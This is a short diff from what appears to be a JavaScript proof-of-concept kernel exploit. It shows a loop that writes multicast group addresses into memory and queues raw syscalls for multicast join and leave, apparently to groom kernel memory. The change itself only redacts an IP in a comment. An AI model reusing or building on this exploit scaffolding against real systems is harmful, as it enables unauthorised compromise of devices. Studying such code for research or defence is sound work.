@@ -7,7 +7,7 @@ function poc_run() {
   for (let i = 0; i < 32; i++) {
     const mr = base + i * 8;
     write32(mr, 0x010101ef + i * 0x01000000); // 239.1.1.(1+i)
-    write32(mr + 4, 0x0100007f);              // 127.0.0.1
+    write32(mr + 4, 0x0100007f);              // <redacted-ip>
     calls.push({ rax: 0x69, address: t.syscall_wrapper, args: [5, 0, 0x80000c, mr, 8], tag: 'j' + i });
   }
   calls.push({ rax: 0x69, address: t.syscall_wrapper, args: [5, 0, 0x80000d, base, 8], tag: 'leave0' });
